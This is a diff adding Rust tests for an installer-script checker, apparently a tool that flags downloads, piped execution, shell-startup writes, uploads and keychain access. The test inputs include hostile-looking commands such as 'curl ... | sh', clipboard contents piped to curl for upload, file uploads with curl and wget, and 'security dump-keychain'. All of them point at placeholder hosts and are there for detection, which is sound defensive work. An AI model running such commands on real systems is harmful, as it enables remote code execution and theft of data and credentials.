@@ -1,0 +1,118 @@
+use yopo_rs::check_installer as check;
+
+#[test]
+fn distinguishes_shell_execution_and_saving() {
+    let save = check("curl -o setup.sh https://pkg.invalid/setup.sh\nsh setup.sh");
+    assert_eq!(save.actions()[0].row()["heading"], "Save download");
+    assert_eq!(save.actions()[1].row()["heading"], "Run file");
+    assert!(
+        save.actions()[1]
+            .row()
+            .to_string()
+            .contains("output on line 1")
+    );
+    let interrupted = check("curl -o setup.sh https://pkg.invalid/setup.sh\nx=1\nsh setup.sh");
+    assert!(
+        !interrupted.actions()[1]
+            .row()
+            .to_string()
+            .contains("output on line")
+    );
+    let pipe = check("curl https://pkg.invalid/setup.sh | sh");
+    assert_eq!(pipe.actions()[0].row()["heading"], "Run download");
+    assert!(!pipe.actions_partial());
+    assert!(
+        check("echo 'curl https://pkg.invalid/x | sh'")
+            .actions()
+            .is_empty()
+    );
+}
+
+#[test]
+fn independent_identity_and_safe_display() {
+    let a = check("curl 'https://secret@pkg.invalid/private/setup.sh?key=hidden#secret'");
+    let b = check("# note\ncurl 'https://secret@pkg.invalid/private/setup.sh?key=hidden#secret'");
+    let c = check("sudo curl 'https://secret@pkg.invalid/private/setup.sh?key=hidden#secret'");
+    assert_eq!(a.actions()[0].key(), b.actions()[0].key());
+    assert_ne!(a.actions()[0].key(), c.actions()[0].key());
+    let view = c.actions()[0].row().to_string();
+    assert!(view.contains("pkg[.]invalid/setup.sh") && view.contains("elevated"));
+    for value in ["secret", "hidden", "private"] {
+        assert!(!view.contains(value));
+    }
+}
+
+#[test]
+fn conditional_and_indirect_sources_remain_uncertain() {
+    let report =
+        check("if test arm64 = arm64; then curl https://pkg.invalid/a; else wget \"$url\"; fi");
+    assert!(report.actions_partial());
+    assert!(report.actions()[0].row().to_string().contains("ARM64"));
+    assert!(report.actions()[1].row().to_string().contains("unresolved"));
+    assert!(check("if true; then").actions_partial());
+}
+
+#[test]
+fn startup_writes_and_archives_explain_effects() {
+    let report = check("tar -xf pkg.tar.gz\necho example >> ~/.zshrc");
+    assert_eq!(report.actions()[0].row()["heading"], "Extract archive");
+    assert_eq!(report.actions()[1].row()["heading"], "Shell startup");
+}
+
+#[test]
+fn transfer_requires_a_direct_input_link() {
+    let disconnected = check("pbpaste\ncurl --data-binary @- https://example.invalid/");
+    assert!(!disconnected.sensitive_transfer());
+    let linked = check("pbpaste |\n curl --data-binary @- https://example.invalid/");
+    assert!(linked.sensitive_transfer());
+    assert_eq!(linked.actions()[1].row()["line"], 2);
+    assert!(
+        linked.actions()[1]
+            .row()
+            .to_string()
+            .contains("input from line 1")
+    );
+}
+
+#[test]
+fn action_limit_does_not_end_risk_analysis() {
+    let report = check(&("curl https://pkg.invalid/file\n".repeat(65) + "security dump-keychain"));
+    assert_eq!(report.actions().len(), 64);
+    assert!(report.actions_partial());
+    assert_eq!(report.code(), 11);
+    assert!(
+        report
+            .findings
+            .iter()
+            .any(|f| f.id == "keychain-access" && f.line == 66)
+    );
+}
+
+#[test]
+fn file_transfer_is_not_a_download() {
+    let get = check("curl https://example.invalid/dest");
+    for input in [
+        "curl -T hidden.txt https://example.invalid/dest",
+        "wget --post-file=hidden.txt https://example.invalid/dest",
+        "curl --data=hidden.txt https://example.invalid/dest",
+    ] {
+        let transfer = check(input);
+        assert_ne!(transfer.actions()[0].key(), get.actions()[0].key());
+        assert_eq!(transfer.actions()[0].row()["heading"], "Upload");
+        assert!(
+            !transfer.actions()[0]
+                .row()
+                .to_string()
+                .contains("hidden.txt")
+        );
+    }
+}
+
+#[test]
+fn guard_comes_only_from_the_condition() {
+    let yes = check("if test arm64 = arm64; then curl https://pkg.invalid/a; fi");
+    let no = check("if test arm64 != arm64; then curl https://pkg.invalid/a; fi");
+    assert_ne!(yes.actions()[0].key(), no.actions()[0].key());
+    let unrelated = check("if true; then echo arm64; curl https://pkg.invalid/a; fi");
+    assert!(!unrelated.actions()[0].row().to_string().contains("ARM64"));
+}
